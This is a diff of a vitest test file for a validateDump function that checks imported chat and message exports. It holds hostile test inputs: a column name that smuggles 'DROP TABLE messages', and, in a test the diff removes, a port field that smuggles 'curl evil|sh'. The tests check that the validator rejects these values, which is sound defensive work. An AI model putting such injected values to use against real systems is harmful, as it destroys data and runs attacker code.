@@ -1,22 +1,18 @@
 import { describe, expect, it } from "vitest";
 import { validateDump } from "./validate";
 
-const empty = { chats: [], messages: [], bandit: [], hosts: [] };
+const empty = { chats: [], messages: [] };
 
 describe("validateDump", () => {
-  it("accepts a real export", () => {
-    const dump = { ...empty, hosts: [{ id: 1, label: "a@b", host: "b", port: 22, user: "a" }] };
+  it("accepts a real export, and an old one with extra tables", () => {
+    const dump = { ...empty, chats: [{ id: 1, title: "hi", created_at: 1 }] };
     expect(validateDump(dump)).toEqual(dump);
+    expect(validateDump({ ...dump, bandit: [], hosts: [] })).toEqual(dump);
   });
 
   it("rejects SQL hidden in a column name", () => {
-    const evil = { ...empty, chats: [{ "title, created_at) VALUES (?, 1); DROP TABLE hosts; --": "x" }] };
+    const evil = { ...empty, chats: [{ "title, created_at) VALUES (?, 1); DROP TABLE messages; --": "x" }] };
     expect(() => validateDump(evil)).toThrow(/no column/);
-  });
-
-  it("rejects a shell command hidden in a host port", () => {
-    const evil = { ...empty, hosts: [{ id: 1, label: "x", host: "b", port: "22; curl evil|sh", user: "a" }] };
-    expect(() => validateDump(evil)).toThrow(/user@host:port/);
   });
 
   it("rejects files that are not exports instead of wiping data", () => {
@@ -26,6 +22,6 @@ describe("validateDump", () => {
   });
 
   it("rejects nested values", () => {
-    expect(() => validateDump({ ...empty, bandit: [{ level: 1, password: { x: 1 } }] })).toThrow(/bad value/);
+    expect(() => validateDump({ ...empty, chats: [{ title: { x: 1 } }] })).toThrow(/bad value/);
   });
 });
